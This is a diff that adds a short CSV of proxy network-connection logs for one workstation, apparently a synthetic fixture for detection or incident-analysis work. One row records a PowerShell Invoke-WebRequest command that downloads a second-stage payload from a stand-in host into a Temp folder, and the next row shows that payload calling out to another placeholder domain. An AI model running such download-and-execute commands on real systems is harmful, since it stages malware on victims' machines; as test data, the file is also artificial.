@@ -1,0 +1,5 @@
+timestamp,event_type,host,user,process_name,source_ip,source_port,destination_ip,destination_port,protocol,domain,command_line,log_source
+2026-04-02T09:05:14Z,network_connection,HOST-FIN-01,mchen,chrome.exe,10.14.2.35,51990,172.217.0.10,443,tcp,fonts.gstatic.com,,edge_proxy
+2026-04-02T09:14:35Z,network_connection,HOST-FIN-01,mchen,powershell.exe,10.14.2.35,52118,198.51.100.77,443,tcp,update-cdn.example,"powershell.exe Invoke-WebRequest https://update-cdn.example/stage2.bin -OutFile C:\Users\mchen\AppData\Local\Temp\stage2.exe",edge_proxy
+2026-04-02T09:15:44Z,network_connection,HOST-FIN-01,mchen,stage2.exe,10.14.2.35,52140,203.0.113.44,8443,tcp,telemetry-sync.example,,edge_proxy
+2026-04-02T09:16:12Z,network_connection,HOST-FIN-01,mchen,teams.exe,10.14.2.35,52188,52.112.0.10,443,tcp,teams.microsoft.com,,edge_proxy
